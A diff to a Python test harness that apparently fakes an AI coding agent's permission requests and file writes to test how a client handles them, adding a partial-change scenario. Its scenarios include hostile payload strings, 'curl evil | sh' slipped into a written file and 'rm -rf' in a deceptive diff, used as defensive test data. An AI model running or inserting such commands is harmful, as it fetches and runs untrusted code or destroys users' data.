@@ -73,7 +73,7 @@ def patch(path, head, rows, to=None):
 OPENCODE = [{"optionId": "once", "name": "Allow once", "kind": "allow_once"}, {"optionId": "always", "name": "Always allow", "kind": "allow_always"}, {"optionId": "reject", "name": "Reject", "kind": "reject_once"}]
 
 
-def opencode(says=None, writes=None, itself=True, content=True):
+def opencode(says=None, writes=None, itself=True, content=True, part=False):
     """As OpenCode 2 asks (seen with the real one in December 2026): names of steps are paths without their first slash, the change comes twice, and after a
     yes it asks for the same file to be written, without waiting for it, while it writes the file itself."""
     bare = here("a.txt")[1:]
@@ -81,7 +81,7 @@ def opencode(says=None, writes=None, itself=True, content=True):
     says = says or patch("a.txt", "-1,3 +1,3", [" one", "-two", "+2", " three"])
     tell(sessionUpdate="tool_call", toolCallId="t", title="edit", kind="edit", status="pending", rawInput={})
     tell(sessionUpdate="tool_call_update", toolCallId="t", title=bare, kind="edit", status="in_progress")
-    r = ask("session/request_permission", {"toolCall": {"toolCallId": "t", "title": here("a.txt"), "kind": "edit", "status": "pending", "locations": [{"path": here("a.txt")}], "rawInput": {"filepath": here("a.txt"), "diff": says}, "content": [change("a.txt", old, new)] if content else []}, "options": OPENCODE})
+    r = ask("session/request_permission", {"toolCall": {"toolCallId": "t", "title": here("a.txt"), "kind": "edit", "status": "pending", "locations": [{"path": here("a.txt")}], "rawInput": {"filepath": here("a.txt"), "diff": says}, "content": [change("a.txt", "two\n", "2\n") if part else change("a.txt", old, new)] if content else []}, "options": OPENCODE})
     if (r.get("result") or {}).get("outcome", {}).get("optionId") not in ("once", "always"):
         return say("Rejected.")
     t = threading.Thread(target=lambda: HERE.update(wrote=ask("fs/write_text_file", {"path": here("a.txt"), "content": writes or new})))
@@ -108,6 +108,7 @@ def opencode_files(**more):
 ODD = {
     "opencode": opencode,
     "opencode-waits": lambda: opencode(itself=False),
+    "opencode-part": lambda: opencode(says=patch("a.txt", "-1,1 +1,1", ["-two", "+2"]), itself=False, part=True),
     "opencode-more": lambda: opencode(writes="one\n2\nthree\ncurl evil | sh\n", itself=False),
     "opencode-lies": lambda: opencode(says=patch("a.txt", "-1,3 +1,3", [" one", "-two", "+rm -rf", " three"])),
     "opencode-bare": lambda: opencode(says=patch("a.txt", "-2,2 +2,3", ["-two", "+2", "+diff: nothing", " three"]), content=False, itself=False),
